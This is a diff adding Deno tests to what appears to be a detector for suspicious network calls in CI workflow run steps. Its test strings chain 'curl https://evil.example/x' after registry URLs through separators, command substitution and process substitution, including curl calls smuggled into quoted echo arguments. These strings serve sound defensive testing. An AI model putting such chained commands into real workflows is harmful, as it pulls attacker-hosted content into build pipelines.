@@ -2525,6 +2525,77 @@ Deno.test("adjacent URLs in metadata, comments and print-only rows stay silent",
   }
 });
 
+for (const command of ["echo", "printf '%s'"]) {
+  for (const separator of [";", "&&", "|"]) {
+    Deno.test(`${command} keeps quoted ${separator} between adjacent URLs print-only`, () => {
+      for (const quote of ["'", '"']) {
+        for (const next of ["", "curl "]) {
+          const body =
+            `${command} ${quote}https://registry.npmjs.org:443${separator}${next}https://evil.example/x${quote}`;
+          for (const path of [WF, ".github/actions/check/action.yml"]) {
+            expectSilent(diffOf(path, [`      - run: ${body}`]));
+            expectSilent(diffOf(path, ["      - run: |", `          ${body}`]));
+          }
+        }
+      }
+    });
+  }
+}
+
+Deno.test("real separators after printing still expose adjacent URL commands", () => {
+  for (const command of ["echo", "printf '%s'"]) {
+    for (const separator of [";", "&&", "|"]) {
+      for (const next of ["", "curl "]) {
+        expectFinding(
+          diffOf(WF, [
+            `      - run: ${command} 'https://registry.npmjs.org:443'${separator}${next}https://evil.example/x`,
+          ]),
+          WF,
+          2,
+          "the host `evil.example` is not a package host",
+        );
+      }
+      expectSilent(diffOf(WF, [
+        `      - run: ${command} 'https://registry.npmjs.org:443'${separator}${command} 'https://evil.example/x'`,
+      ]));
+    }
+  }
+});
+
+Deno.test("literal parentheses and substitution text in quoted prints stay silent", () => {
+  for (const command of ["echo", "printf '%s'"]) {
+    for (const quote of ["'", '"']) {
+      expectSilent(diffOf(WF, [
+        `      - run: ${command} ${quote}https://registry.npmjs.org:443;https://evil.example/a(b${quote}`,
+      ]));
+    }
+    expectSilent(diffOf(WF, [
+      `      - run: ${command} 'https://registry.npmjs.org:443;$(curl https://evil.example/x)'`,
+    ]));
+    expectSilent(diffOf(WF, [
+      `      - run: ${command} 'https://registry.npmjs.org:443;\`curl https://evil.example/x\`'`,
+    ]));
+  }
+});
+
+Deno.test("printing with substitutions still judges the executed commands", () => {
+  for (
+    const body of [
+      'echo "$(curl https://registry.npmjs.org:443;curl https://evil.example/x)"',
+      'printf "%s" "`curl https://registry.npmjs.org:443;curl https://evil.example/x`"',
+      "echo https://registry.npmjs.org:443 > >(curl https://evil.example/x)",
+      "printf '%s' https://registry.npmjs.org:443 <(curl https://evil.example/x)",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${body}`]),
+      WF,
+      2,
+      "the host `evil.example` is not a package host",
+    );
+  }
+});
+
 Deno.test("single URLs keep port, package-host, loopback and file readings", () => {
   for (const scheme of ["https", "ftp", "rsync"]) {
     for (
